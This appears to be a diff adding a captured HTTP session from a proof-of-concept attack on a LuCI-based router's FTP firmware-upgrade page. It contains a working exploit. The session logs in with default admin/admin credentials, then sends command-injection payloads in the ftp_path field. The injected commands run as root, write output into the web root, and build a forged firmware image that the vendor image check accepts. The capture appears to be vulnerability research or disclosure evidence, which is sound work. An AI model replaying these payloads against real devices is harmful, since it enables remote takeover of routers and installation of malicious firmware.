@@ -1,0 +1,759 @@
+
+##### [0-boot] GET /
+> Host: 192.168.1.1
+> Connection: close
+< HTTP/1.1 200 OK
+< Connection: close
+< ETag: "2165-1a3-64d1adfd"
+< Last-Modified: Tue, 08 Aug 2023 02:52:45 GMT
+< Date: Mon, 28 Dec 2026 15:23:38 GMT
+< Content-Type: text/html
+< Content-Length: 419
+< [body]
+<?xml version="1.0" encoding="utf-8"?>
+<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.1//EN" "http://www.w3.org/TR/xhtml11/DTD/xhtml11.dtd">
+<html xmlns="http://www.w3.org/1999/xhtml">
+<head>
+<meta http-equiv="refresh" content="0; URL=/cgi-bin/luci" />
+</head>
+<body style="background-color: black">
+<a style="color: white; text-decoration: none" href="/cgi-bin/luci">LuCI - Lua Configuration Interface</a>
+</body>
+</html>
+
+
+##### [1-unauth-post] POST /cgi-bin/luci/admin/administrate/ftp_upgrade
+> Host: 192.168.1.1
+> Connection: close
+> Content-Type: application/x-www-form-urlencoded
+> [body] ftp_path=x%3B+%7B+echo+%27%3D%3D+B06-16+PoC%3A+command+injected+through+ftp_path+%3D%3D%27%3B+date%3B+id%3B+uname+-a%3B+echo+%22parent%3A+%24%28tr+%27%5C0%27+%27+%27+%3C%2Fproc%2F%24PPID%2Fcmdline%29%22%3B+echo+%22grandparent%3A+%24%28tr+%27%5C0%27+%27+%27+%3C%2Fproc%2F%24%28grep+PPid+%2Fproc%2F%24PPID%2Fstatus+%7C+cut+-f2%29%2Fcmdline%29%22%3B+%7D+%3E+%2Fwww%2Fb0616_poc.txt+2%3E%261%3B+%23&save_config=2&ftp_flash=2&ftp_ip=127.0.0.1&ftp_port=2121&ftp_username=u&ftp_password=p
+< HTTP/1.1 200 OK
+< Connection: close
+< Transfer-Encoding: chunked
+< Content-Type: text/html; charset=utf-8
+< Cache-Control: no-cache
+< Expires: 0
+< [body]
+<!DOCTYPE html>
+<html lang="en">
+ <head>
+  <meta charset="utf-8">
+  <title> Router</title>
+  <!--[if lt IE 9]><script src="/luci-static/top-iot/html5.js"></script><![endif]-->
+  <meta name="viewport" content="initial-scale=1.0">
+  <link rel="stylesheet" href="/luci-static/top-iot/cascade.css">
+  <link rel="stylesheet" href="/luci-static/resources/jquery-ui.min.css">
+  <link rel="stylesheet" media="only screen and (max-device-width: 854px)" href="/luci-static/top-iot/mobile.css" type="text/css" />
+  <link rel="shortcut icon" href="/luci-static/top-iot/favicon.ico">
+  <script src="/luci-static/resources/xhr.js"></script>
+  <script src="/luci-static/resources/jquery-1.11.1.min.js"></script>
+  <script src="/luci-static/resources/jquery-ui.min.js"></script>
+ </head>
+
+ <body class="lang_en">
+
+
+
+<script>
+if(window.parent != self) {
+       window.parent.location.reload();
+}
+</script>
+
+<form method="post" action="/cgi-bin/luci/admin/administrate/ftp_upgrade">
+	<div class="cbi-map">
+		<h2><a id="content" name="content">Authorization Required</a></h2>
+		<div class="cbi-map-descr">
+			Please enter your username and password.</div>
+		<fieldset class="cbi-section"><fieldset class="cbi-section-node">
+			<div class="cbi-value">
+				<label class="cbi-value-title">Username</label>
+				<div class="cbi-value-field">
+					<input class="cbi-input-user" type="text" name="username" value="admin" />
+				</div>
+			</div>
+			<div class="cbi-value cbi-value-last">
+				<label class="cbi-value-title">Password</label>
+				<div class="cbi-value-field">
+					<input id="focus_password" class="cbi-input-password" type="password" name="password" />
+				</div>
+			</div>
+		</fieldset></fieldset>
+	</div>
+
+	<div style="margin-left: 200px">
+		<input type="submit" value="Login" class="cbi-button cbi-button-apply" />
+		<input type="reset" value="Reset" class="cbi-button cbi-button-reset" />
+	</div>
+</form>
+<script type="text/javascript">//<![CDATA[
+	var input = document.getElementById('focus_password');
+	if (input)
+		input.focus();
+//]]></script>
+
+
+
+</body>
+</html>
+
+
+
+
+##### [2-unauth-marker] GET /b0616_poc.txt
+> Host: 192.168.1.1
+> Connection: close
+< HTTP/1.1 404 Not Found
+< Connection: close
+< Transfer-Encoding: chunked
+< Content-Type: text/html
+< [body]
+<h1>Not Found</h1>The requested URL /b0616_poc.txt was not found on this server.
+
+##### [3-login] POST /cgi-bin/luci
+> Host: 192.168.1.1
+> Connection: close
+> Content-Type: application/x-www-form-urlencoded
+> [body] username=admin&password=admin
+< HTTP/1.1 200 OK
+< Connection: close
+< Transfer-Encoding: chunked
+< Set-Cookie: sysauth=99dab5060477638393b8159bae15993e; path=/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228
+< Content-Type: text/html
+< Cache-Control: no-cache
+< Expires: 0
+< [body]
+<!DOCTYPE html>
+<!DOCTYPE html>
+<html lang="en">
+ <head>
+  <meta charset="utf-8">
+  <title> Router</title>
+  <!--[if lt IE 9]><script src="/luci-static/top-iot/html5.js"></script><![endif]-->
+  <meta name="viewport" content="initial-scale=1.0">
+  <link rel="stylesheet" href="/luci-static/top-iot/cascade.css">
+  <link rel="stylesheet" href="/luci-static/resources/jquery-ui.min.css">
+  <link rel="stylesheet" media="only screen and (max-device-width: 854px)" href="/luci-static/top-iot/mobile.css" type="text/css" />
+  <link rel="shortcut icon" href="/luci-static/top-iot/favicon.ico">
+  <script src="/luci-static/resources/xhr.js"></script>
+  <script src="/luci-static/resources/jquery-1.11.1.min.js"></script>
+  <script src="/luci-static/resources/jquery-ui.min.js"></script>
+ </head>
+
+ <body class="lang_en">
+
+
+<script type="text/javascript">
+	$(document).ready(function() {
+		$("h3.menu").click(function (e) {
+			var menu_block = $(this).next();
+			if (menu_block != null) { 
+				$("ul.sub-nav").not(menu_block).hide("fast");
+				menu_block.slideToggle("fast");
+			}
+			$(this).toggleClass("item-title-unfold");
+			$("h3.menu").not($(this)).removeClass("item-title-unfold");
+			e.preventDefault();
+		});
+		$("span.menu").click(function(e) {
+			var link_href = $(this).attr("id");
+			if (link_href.indexOf("logout") > 0) {
+				window.location = link_href;
+				return
+			}
+			$("span.menu").css("color","rgb(109,109,109)");
+			$(this).css("color", "rgb(6,81,201)");
+			$("#right-window").attr("src", link_href);
+		});
+	});
+</script>
+
+  <div class="header">
+   <div class="fill">
+    <div class="container">
+    <img src="/luci-static/top-iot/logo_oem.jpg">
+	
+	<div class="pull-right">
+      <span id="xhr_poll_status" style="display:none" onclick="XHR.running() ? XHR.halt() : XHR.run()">
+       <span class="label success" id="xhr_poll_status_on">Auto Refresh on</span>
+       <span class="label" id="xhr_poll_status_off" style="display:none">Auto Refresh off</span>
+      </span>
+     </div>
+	
+    </div>
+   </div>
+  </div><div id="maincontent" class="container">
+	<div id="left-menu">
+     <ul class="nav">
+        <li>
+			<h3 class="menu item-title-fold">
+			<a class="menu" href="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/view">View</a>
+			</h3>
+	 <ul class="sub-nav">
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/view/overview">System</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/view/network">Network</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/view/route">Routes</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/view/syslog">System Log</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/view/vpn">VPN Status</span>
+	  </li>
+	</ul>
+        </li>
+	
+        <li>
+			<h3 class="menu item-title-fold">
+			<a class="menu" href="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/setup">Setup</a>
+			</h3>
+	 <ul class="sub-nav">
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/setup/wan">WAN</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/setup/lan">LAN</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/setup/wireless">Wireless</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/setup/wireless_client">Wireless Client</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/setup/online_detection">Online Detection</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/setup/diagnostics">Diagnostics</span>
+	  </li>
+	</ul>
+        </li>
+	
+        <li>
+			<h3 class="menu item-title-fold">
+			<a class="menu" href="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/secure">Secure</a>
+			</h3>
+	 <ul class="sub-nav">
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/secure/dmz">DMZ Host</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/secure/forwards">Port Forwards</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/secure/rules">Traffic Rules</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/secure/custom">Custom</span>
+	  </li>
+	</ul>
+        </li>
+	
+        <li>
+			<h3 class="menu item-title-fold">
+			<a class="menu" href="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/vpn">VPN</a>
+			</h3>
+	 <ul class="sub-nav">
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/vpn/pptp">PPTP</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/vpn/l2tp">L2TP</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/vpn/ipsec">IPSec</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/vpn/openvpn">OpenVPN</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/vpn/vxlan">VXLAN</span>
+	  </li>
+	</ul>
+        </li>
+	
+        <li>
+			<h3 class="menu item-title-fold">
+			<a class="menu" href="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/advanced">Advanced</a>
+			</h3>
+	 <ul class="sub-nav">
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/advanced/send_sms">Send SMS</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/advanced/static_routes">Static Routes</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/advanced/oray">Oray</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/advanced/netflow">Net Flow</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/advanced/gps_client">BS Location</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/advanced/gpsd">GPS Location</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/advanced/dyndns">Dynamic DNS</span>
+	  </li>
+	  
+	  <li>
+	  <span class="menu" id="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/advanced/eoip">EOIP</span>
+	  </li>
+	  
+	  <li>
+	  <span class="me
+...[truncated, 11042 body bytes]...
+
+##### [4-auth-page] GET /cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/administrate/ftp_upgrade
+> Host: 192.168.1.1
+> Connection: close
+> Cookie: sysauth=99dab5060477638393b8159bae15993e
+< HTTP/1.1 200 OK
+< Connection: close
+< Transfer-Encoding: chunked
+< Content-Type: text/html; charset=utf-8
+< Cache-Control: no-cache
+< Expires: 0
+< [body]
+<!DOCTYPE html>
+<html lang="en">
+ <head>
+  <meta charset="utf-8">
+  <title> Router</title>
+  <!--[if lt IE 9]><script src="/luci-static/top-iot/html5.js"></script><![endif]-->
+  <meta name="viewport" content="initial-scale=1.0">
+  <link rel="stylesheet" href="/luci-static/top-iot/cascade.css">
+  <link rel="stylesheet" href="/luci-static/resources/jquery-ui.min.css">
+  <link rel="stylesheet" media="only screen and (max-device-width: 854px)" href="/luci-static/top-iot/mobile.css" type="text/css" />
+  <link rel="shortcut icon" href="/luci-static/top-iot/favicon.ico">
+  <script src="/luci-static/resources/xhr.js"></script>
+  <script src="/luci-static/resources/jquery-1.11.1.min.js"></script>
+  <script src="/luci-static/resources/jquery-ui.min.js"></script>
+ </head>
+
+ <body class="lang_en">
+
+
+
+<script language="javascript" type="text/javascript">
+function ftpDownloadProcess() {
+	var ftp_flash = document.getElementById("ftp_flash");
+	ftp_flash.value = "2";
+	var ul1 = document.getElementById("ftp_animation");
+	var ul2 = document.getElementById("ftp_upload");
+	if (ul1.style.display == "block") {
+		ul1.style.display = "none";
+	} else {
+		ul1.style.display = "block";
+		ul2.style.display = "none";
+	}
+}
+
+function configSaveProcess() {
+	var save_config = document.getElementById("save_config");
+	save_config.value = "2";
+}
+
+</script>
+<h2><a id="content" name="content">FTP server remote firmware upgrade</a></h2>
+
+<fieldset class="cbi-section">
+	
+	<fieldset class="cbi-section">
+			<form method="post" action="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/administrate/ftp_upgrade" enctype="multipart/form-data">
+				<div class="cbi-section-descr">Download the compatible sysupgrade firmware from the FTP server to refresh the current system.</div>
+				<div class="cbi-section-node">
+					<div class="cbi-value cbi-value-last">
+						<div class="cbi-value">
+							<label class="cbi-value-title">FTP IP</label>
+								<div class="cbi-value-field">
+									<input type="text" class="cbi-input-text" name="ftp_ip" id="ftp_ip" value="isodev.picp.net">
+								</div>
+						</div>
+						<div class="cbi-value">
+							<label class="cbi-value-title">FTP Port</label>
+							<div class="cbi-value-field">
+								<input type="text" class="cbi-input-text" name="ftp_port" id="ftp_port" value="9010">
+							</div>
+						</div>
+						<div class="cbi-value">
+							<label class="cbi-value-title">FTP Username</label>
+							<div class="cbi-value-field">
+								<input type="text" class="cbi-input-text" name="ftp_username" id="ftp_username" value="admin">
+							</div>
+						</div>
+						<div class="cbi-value">
+							<label class="cbi-value-title">FTP Password</label>
+							<div class="cbi-value-field">
+								<input type="password" class="cbi-input-password" name="ftp_password" id="ftp_password" value="123456">
+								<img src="/luci-static/resources/cbi/reload.gif" style="vertical-align:middle" title="Show/hide password" onclick="var e = document.getElementById('ftp_password'); e.type = (e.type=='password') ? 'text' : 'password';">
+							</div>
+						</div>
+						<div class="cbi-value">
+							<label class="cbi-value-title">FTP Path</label>
+							<div class="cbi-value-field">
+								<input type="text" class="cbi-input-text" name="ftp_path" id="ftp_path" value="/firmware.img">
+							</div>
+						</div>
+						<div class="cbi-value-field">
+							<input type="hidden" name="save_config" id="save_config" value="1" />
+							<input type="submit" class="cbi-button cbi-input-apply" value="Save config" id="ftp_save" onclick="configSaveProcess()" />
+							<input type="hidden" name="ftp_flash" id="ftp_flash" value="1" />
+							<input type="submit" class="cbi-button cbi-input-apply" style="margin-left: 15px;" value="Flash image" id="ftp_upload" onclick="ftpDownloadProcess()" />
+							<td colspan="2" >
+							<div align="left" id="ftp_animation" style="position:relative;top:0;left:0;display:none">
+							<br><img src="/luci-static/top-iot/upload.gif" width="290" height="82" alt="" border="0"></div>
+							</td>
+						</div>
+					</div>
+				</div>
+
+				
+			</form>
+		
+	</fieldset>
+
+</fieldset>
+
+</body>
+</html>
+
+
+
+
+##### [5-inject-p1] POST /cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/administrate/ftp_upgrade
+> Host: 192.168.1.1
+> Connection: close
+> Content-Type: application/x-www-form-urlencoded
+> Cookie: sysauth=99dab5060477638393b8159bae15993e
+> [body] ftp_path=x%3B+%7B+echo+%27%3D%3D+B06-16+PoC%3A+command+injected+through+ftp_path+%3D%3D%27%3B+date%3B+id%3B+uname+-a%3B+echo+%22parent%3A+%24%28tr+%27%5C0%27+%27+%27+%3C%2Fproc%2F%24PPID%2Fcmdline%29%22%3B+echo+%22grandparent%3A+%24%28tr+%27%5C0%27+%27+%27+%3C%2Fproc%2F%24%28grep+PPid+%2Fproc%2F%24PPID%2Fstatus+%7C+cut+-f2%29%2Fcmdline%29%22%3B+%7D+%3E+%2Fwww%2Fb0616_poc.txt+2%3E%261%3B+%23&save_config=2&ftp_flash=2&ftp_ip=127.0.0.1&ftp_port=2121&ftp_username=u&ftp_password=p
+< HTTP/1.1 200 OK
+< Connection: close
+< Transfer-Encoding: chunked
+< Content-Type: text/html; charset=utf-8
+< Cache-Control: no-cache
+< Expires: 0
+< [body]
+<!DOCTYPE html>
+<html lang="en">
+ <head>
+  <meta charset="utf-8">
+  <title> Router</title>
+  <!--[if lt IE 9]><script src="/luci-static/top-iot/html5.js"></script><![endif]-->
+  <meta name="viewport" content="initial-scale=1.0">
+  <link rel="stylesheet" href="/luci-static/top-iot/cascade.css">
+  <link rel="stylesheet" href="/luci-static/resources/jquery-ui.min.css">
+  <link rel="stylesheet" media="only screen and (max-device-width: 854px)" href="/luci-static/top-iot/mobile.css" type="text/css" />
+  <link rel="shortcut icon" href="/luci-static/top-iot/favicon.ico">
+  <script src="/luci-static/resources/xhr.js"></script>
+  <script src="/luci-static/resources/jquery-1.11.1.min.js"></script>
+  <script src="/luci-static/resources/jquery-ui.min.js"></script>
+ </head>
+
+ <body class="lang_en">
+
+
+
+<script language="javascript" type="text/javascript">
+function ftpDownloadProcess() {
+	var ftp_flash = document.getElementById("ftp_flash");
+	ftp_flash.value = "2";
+	var ul1 = document.getElementById("ftp_animation");
+	var ul2 = document.getElementById("ftp_upload");
+	if (ul1.style.display == "block") {
+		ul1.style.display = "none";
+	} else {
+		ul1.style.display = "block";
+		ul2.style.display = "none";
+	}
+}
+
+function configSaveProcess() {
+	var save_config = document.getElementById("save_config");
+	save_config.value = "2";
+}
+
+</script>
+<h2><a id="content" name="content">FTP server remote firmware upgrade</a></h2>
+
+<fieldset class="cbi-section">
+	
+	<fieldset class="cbi-section">
+			<form method="post" action="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/administrate/ftp_upgrade" enctype="multipart/form-data">
+				<div class="cbi-section-descr">Download the compatible sysupgrade firmware from the FTP server to refresh the current system.</div>
+				<div class="cbi-section-node">
+					<div class="cbi-value cbi-value-last">
+						<div class="cbi-value">
+							<label class="cbi-value-title">FTP IP</label>
+								<div class="cbi-value-field">
+									<input type="text" class="cbi-input-text" name="ftp_ip" id="ftp_ip" value="127.0.0.1">
+								</div>
+						</div>
+						<div class="cbi-value">
+							<label class="cbi-value-title">FTP Port</label>
+							<div class="cbi-value-field">
+								<input type="text" class="cbi-input-text" name="ftp_port" id="ftp_port" value="2121">
+							</div>
+						</div>
+						<div class="cbi-value">
+							<label class="cbi-value-title">FTP Username</label>
+							<div class="cbi-value-field">
+								<input type="text" class="cbi-input-text" name="ftp_username" id="ftp_username" value="u">
+							</div>
+						</div>
+						<div class="cbi-value">
+							<label class="cbi-value-title">FTP Password</label>
+							<div class="cbi-value-field">
+								<input type="password" class="cbi-input-password" name="ftp_password" id="ftp_password" value="p">
+								<img src="/luci-static/resources/cbi/reload.gif" style="vertical-align:middle" title="Show/hide password" onclick="var e = document.getElementById('ftp_password'); e.type = (e.type=='password') ? 'text' : 'password';">
+							</div>
+						</div>
+						<div class="cbi-value">
+							<label class="cbi-value-title">FTP Path</label>
+							<div class="cbi-value-field">
+								<input type="text" class="cbi-input-text" name="ftp_path" id="ftp_path" value="x; { echo '== B06-16 PoC: command injected through ftp_path =='; date; id; uname -a; echo "parent: $(tr '\0' ' ' </proc/$PPID/cmdline)"; echo "grandparent: $(tr '\0' ' ' </proc/$(grep PPid /proc/$PPID/status | cut -f2)/cmdline)"; } > /www/b0616_poc.txt 2>&1; #">
+							</div>
+						</div>
+						<div class="cbi-value-field">
+							<input type="hidden" name="save_config" id="save_config" value="1" />
+							<input type="submit" class="cbi-button cbi-input-apply" value="Save config" id="ftp_save" onclick="configSaveProcess()" />
+							<input type="hidden" name="ftp_flash" id="ftp_flash" value="1" />
+							<input type="submit" class="cbi-button cbi-input-apply" style="margin-left: 15px;" value="Flash image" id="ftp_upload" onclick="ftpDownloadProcess()" />
+							<td colspan="2" >
+							<div align="left" id="ftp_animation" style="position:relative;top:0;left:0;display:none">
+							<br><img src="/luci-static/top-iot/upload.gif" width="290" height="82" alt="" border="0"></div>
+							</td>
+						</div>
+					</div>
+				</div>
+
+				
+					<div class="cbi-section-error">The uploaded image file does not contain a supported format. Make sure that you choose the generic image format for your platform. </div>
+				
+			</form>
+		
+	</fieldset>
+
+</fieldset>
+
+</body>
+</html>
+
+
+
+
+##### [6-marker] GET /b0616_poc.txt
+> Host: 192.168.1.1
+> Connection: close
+< HTTP/1.1 200 OK
+< Connection: close
+< ETag: "2885-16e-6b327efd"
+< Last-Modified: Mon, 28 Dec 2026 15:23:41 GMT
+< Date: Mon, 28 Dec 2026 15:23:41 GMT
+< Content-Type: text/plain
+< Content-Length: 366
+< [body]
+== B06-16 PoC: command injected through ftp_path ==
+Mon Dec 28 23:23:41 GMT 2026
+uid=0(admin) gid=0(root)
+Linux router 4.19.0-21-4kc-malta #1 SMP Debian 4.19.249-2 (2022-06-30) mips GNU/Linux
+parent: /usr/bin/lua /www/cgi-bin/luci 
+grandparent: /usr/sbin/uhttpd -f -h /www -r router -x /cgi-bin -u /ubus -t 300 -T 30 -k 20 -A 1 -n 3 -N 100 -p 0.0.0.0:80 -p [::]:80 
+
+
+##### [7-inject-p2] POST /cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/administrate/ftp_upgrade
+> Host: 192.168.1.1
+> Connection: close
+> Content-Type: application/x-www-form-urlencoded
+> Cookie: sysauth=99dab5060477638393b8159bae15993e
+> [body] ftp_path=y%3B+%7B+echo+%27%3D%3D+B06-16%3A+vendor+image+gate+on+a+forged+image+%3D%3D%27%3B+head+-c+32+%2Fdev%2Fzero+%3E+%2Ftmp%2Fb0616_forged.img%3B+printf+%27FORGED-B0616+MT7628+MT7621+image%2C+not+vendor-signed%27+%3E%3E+%2Ftmp%2Fb0616_forged.img%3B+head+-c+400+%2Fdev%2Fzero+%3E%3E+%2Ftmp%2Fb0616_forged.img%3B+head+-c+2048+%2Fdev%2Furandom+%3E%3E+%2Ftmp%2Fb0616_forged.img%3B+ls+-l+%2Ftmp%2Fb0616_forged.img%3B+.+%2Flib%2Ffunctions.sh%3B+include+%2Flib%2Fupgrade%3B+platform_check_image+%2Ftmp%2Fb0616_forged.img%3B+echo+%22platform_check_image%28forged%29+rc%3D%24%3F%22%3B+%7D+%3E+%2Fwww%2Fb0616_gate.txt+2%3E%261%3B+%23&save_config=2&ftp_flash=2&ftp_ip=127.0.0.1&ftp_port=2121&ftp_username=u&ftp_password=p
+< HTTP/1.1 200 OK
+< Connection: close
+< Transfer-Encoding: chunked
+< Content-Type: text/html; charset=utf-8
+< Cache-Control: no-cache
+< Expires: 0
+< [body]
+<!DOCTYPE html>
+<html lang="en">
+ <head>
+  <meta charset="utf-8">
+  <title> Router</title>
+  <!--[if lt IE 9]><script src="/luci-static/top-iot/html5.js"></script><![endif]-->
+  <meta name="viewport" content="initial-scale=1.0">
+  <link rel="stylesheet" href="/luci-static/top-iot/cascade.css">
+  <link rel="stylesheet" href="/luci-static/resources/jquery-ui.min.css">
+  <link rel="stylesheet" media="only screen and (max-device-width: 854px)" href="/luci-static/top-iot/mobile.css" type="text/css" />
+  <link rel="shortcut icon" href="/luci-static/top-iot/favicon.ico">
+  <script src="/luci-static/resources/xhr.js"></script>
+  <script src="/luci-static/resources/jquery-1.11.1.min.js"></script>
+  <script src="/luci-static/resources/jquery-ui.min.js"></script>
+ </head>
+
+ <body class="lang_en">
+
+
+
+<script language="javascript" type="text/javascript">
+function ftpDownloadProcess() {
+	var ftp_flash = document.getElementById("ftp_flash");
+	ftp_flash.value = "2";
+	var ul1 = document.getElementById("ftp_animation");
+	var ul2 = document.getElementById("ftp_upload");
+	if (ul1.style.display == "block") {
+		ul1.style.display = "none";
+	} else {
+		ul1.style.display = "block";
+		ul2.style.display = "none";
+	}
+}
+
+function configSaveProcess() {
+	var save_config = document.getElementById("save_config");
+	save_config.value = "2";
+}
+
+</script>
+<h2><a id="content" name="content">FTP server remote firmware upgrade</a></h2>
+
+<fieldset class="cbi-section">
+	
+	<fieldset class="cbi-section">
+			<form method="post" action="/cgi-bin/luci/;stok=82227cdb4a032109f35a015c3e957228/admin/administrate/ftp_upgrade" enctype="multipart/form-data">
+				<div class="cbi-section-descr">Download the compatible sysupgrade firmware from the FTP server to refresh the current system.</div>
+				<div class="cbi-section-node">
+					<div class="cbi-value cbi-value-last">
+						<div class="cbi-value">
+							<label class="cbi-value-title">FTP IP</label>
+								<div class="cbi-value-field">
+									<input type="text" class="cbi-input-text" name="ftp_ip" id="ftp_ip" value="127.0.0.1">
+								</div>
+						</div>
+						<div class="cbi-value">
+							<label class="cbi-value-title">FTP Port</label>
+							<div class="cbi-value-field">
+								<input type="text" class="cbi-input-text" name="ftp_port" id="ftp_port" value="2121">
+							</div>
+						</div>
+						<div class="cbi-value">
+							<label class="cbi-value-title">FTP Username</label>
+							<div class="cbi-value-field">
+								<input type="text" class="cbi-input-text" name="ftp_username" id="ftp_username" value="u">
+							</div>
+						</div>
+						<div class="cbi-value">
+							<label class="cbi-value-title">FTP Password</label>
+							<div class="cbi-value-field">
+								<input type="password" class="cbi-input-password" name="ftp_password" id="ftp_password" value="p">
+								<img src="/luci-static/resources/cbi/reload.gif" style="vertical-align:middle" title="Show/hide password" onclick="var e = document.getElementById('ftp_password'); e.type = (e.type=='password') ? 'text' : 'password';">
+							</div>
+						</div>
+						<div class="cbi-value">
+							<label class="cbi-value-title">FTP Path</label>
+							<div class="cbi-value-field">
+								<input type="text" class="cbi-input-text" name="ftp_path" id="ftp_path" value="y; { echo '== B06-16: vendor image gate on a forged image =='; head -c 32 /dev/zero > /tmp/b0616_forged.img; printf 'FORGED-B0616 MT7628 MT7621 image, not vendor-signed' >> /tmp/b0616_forged.img; head -c 400 /dev/zero >> /tmp/b0616_forged.img; head -c 2048 /dev/urandom >> /tmp/b0616_forged.img; ls -l /tmp/b0616_forged.img; . /lib/functions.sh; include /lib/upgrade; platform_check_image /tmp/b0616_forged.img; echo "platform_check_image(forged) rc=$?"; } > /www/b0616_gate.txt 2>&1; #">
+							</div>
+						</div>
+						<div class="cbi-value-field">
+							<input type="hidden" name="save_config" id="save_config" value="1" />
+							<input type="submit" class="cbi-button cbi-input-apply" value="Save config" id="ftp_save" onclick="configSaveProcess()" />
+							<input type="hidden" name="ftp_flash" id="ftp_flash" value="1" />
+							<input type="submit" class="cbi-button cbi-input-apply" style="margin-left: 15px;" value="Flash image" id="ftp_upload" onclick="ftpDownloadProcess()" />
+							<td colspan="2" >
+							<div align="left" id="ftp_animation" style="position:relative;top:0;left:0;display:none">
+							<br><img src="/luci-static/top-iot/upload.gif" width="290" height="82" alt="" border="0"></div>
+							</td>
+						</div>
+					</div>
+				</div>
+
+				
+					<div class="cbi-section-error">The uploaded image file does not contain a supported format. Make sure that you choose the generic image format for your platform. </div>
+				
+			</form>
+		
+	</fieldset>
+
+</fieldset>
+
+</body>
+</html>
+
+
+
+
+##### [8-gate] GET /b0616_gate.txt
+> Host: 192.168.1.1
+> Connection: close
+< HTTP/1.1 200 OK
+< Connection: close
+< ETag: "28a8-e1-6b327efe"
+< Last-Modified: Mon, 28 Dec 2026 15:23:42 GMT
+< Date: Mon, 28 Dec 2026 15:23:42 GMT
+< Content-Type: text/plain
+< Content-Length: 225
+< [body]
+== B06-16: vendor image gate on a forged image ==
+-rw-r--r--    1 admin    root          2531 Dec 28 23:23 /tmp/b0616_forged.img
+sh: bad number
+Image name is FORGED-B0616 MT7628 MT7621 image
+platform_check_image(forged) rc=0
+
+
+##### [9-after] GET /
+> Host: 192.168.1.1
+> Connection: close
+< HTTP/1.1 200 OK
+< Connection: close
+< ETag: "2165-1a3-64d1adfd"
+< Last-Modified: Tue, 08 Aug 2023 02:52:45 GMT
+< Date: Mon, 28 Dec 2026 15:23:42 GMT
+< Content-Type: text/html
+< Content-Length: 419
+< [body]
+<?xml version="1.0" encoding="utf-8"?>
+<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.1//EN" "http://www.w3.org/TR/xhtml11/DTD/xhtml11.dtd">
+<html xmlns="http://www.w3.org/1999/xhtml">
+<head>
+<meta http-equiv="refresh" content="0; URL=/cgi-bin/luci" />
+</head>
+<body style="background-color: black">
+<a style="color: white; text-decoration: none" href="/cgi-bin/luci">LuCI - Lua Configuration Interface</a>
+</body>
